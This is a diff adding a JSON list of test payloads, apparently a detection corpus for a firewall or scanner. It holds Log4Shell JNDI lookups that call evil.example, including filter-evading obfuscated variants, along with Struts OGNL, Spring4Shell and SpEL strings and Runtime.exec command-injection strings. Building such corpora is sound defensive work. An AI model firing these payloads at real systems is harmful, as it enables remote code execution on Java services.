@@ -1,0 +1,206 @@
+[
+ {
+  "id": "java_code-001",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${jndi:ldap://evil.example/a}"
+ },
+ {
+  "id": "java_code-002",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${jndi:rmi://evil.example/a}"
+ },
+ {
+  "id": "java_code-003",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${jndi:dns://evil.example}"
+ },
+ {
+  "id": "java_code-004",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${${::-j}ndi:ldap://evil.example/a}"
+ },
+ {
+  "id": "java_code-005",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${${lower:j}ndi:ldap://evil.example/a}"
+ },
+ {
+  "id": "java_code-006",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${${upper:j}${upper:n}${upper:d}i:ldap://evil.example/a}"
+ },
+ {
+  "id": "java_code-007",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${j${::-n}di:ldap://evil.example/a}"
+ },
+ {
+  "id": "java_code-008",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${${env:NaN:-j}ndi${env:NaN:-:}ldap://evil.example/a}"
+ },
+ {
+  "id": "java_code-009",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${jndi:ldaps://evil.example/a}"
+ },
+ {
+  "id": "java_code-010",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${jndi:ldap://127.0.0.1:1389/Exploit}"
+ },
+ {
+  "id": "java_code-011",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "%24%7Bjndi%3Aldap%3A%2F%2Fevil.example%2Fa%7D"
+ },
+ {
+  "id": "java_code-012",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${jndi:${lower:l}${lower:d}ap://evil.example/a}"
+ },
+ {
+  "id": "java_code-013",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "%{(#_memberAccess['allowStaticMethodAccess']=true)}"
+ },
+ {
+  "id": "java_code-014",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "encoded": true,
+  "value": "%{#context['xwork.MethodAccessor.denyMethodExecution']=false}"
+ },
+ {
+  "id": "java_code-015",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${T(java.lang.Runtime).getRuntime().exec('id')}"
+ },
+ {
+  "id": "java_code-016",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "T(java.lang.Runtime).getRuntime().exec('id')"
+ },
+ {
+  "id": "java_code-017",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "#rt=@java.lang.Runtime@getRuntime(),#rt.exec('id')"
+ },
+ {
+  "id": "java_code-018",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "class.module.classLoader.resources.context.parent.pipeline.first.pattern=x"
+ },
+ {
+  "id": "java_code-019",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "class.classLoader.URLs[0]=x"
+ },
+ {
+  "id": "java_code-020",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "new java.lang.ProcessBuilder('id').start()"
+ },
+ {
+  "id": "java_code-021",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "java.lang.Runtime.getRuntime().exec('id')"
+ },
+ {
+  "id": "java_code-022",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "new javax.script.ScriptEngineManager().getEngineByName('js')"
+ },
+ {
+  "id": "java_code-023",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "Class.forName('java.lang.Runtime')"
+ },
+ {
+  "id": "java_code-024",
+  "module": "java_code",
+  "kind": "arg",
+  "name": "id",
+  "value": "${(#_=#attr['struts.valueStack']).(#cr=#_['com.opensymphony.xwork2.ActionContext.container'])}"
+ },
+ {
+  "id": "java_code-025",
+  "module": "java_code",
+  "kind": "header",
+  "name": "user-agent",
+  "value": "${jndi:ldap://evil.example/a}"
+ },
+ {
+  "id": "java_code-026",
+  "module": "java_code",
+  "kind": "header",
+  "name": "x-api-version",
+  "value": "${jndi:ldap://evil.example/a}"
+ },
+ {
+  "id": "java_code-027",
+  "module": "java_code",
+  "kind": "header",
+  "name": "content-type",
+  "value": "%{(#nike='multipart/form-data').(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS)}"
+ },
+ {
+  "id": "java_code-028",
+  "module": "java_code",
+  "kind": "json",
+  "value": "{\"name\":\"${jndi:ldap://evil.example/a}\"}"
+ },
+ {
+  "id": "java_code-029",
+  "module": "java_code",
+  "kind": "path",
+  "value": "/${jndi:ldap://evil.example/a}"
+ }
+]
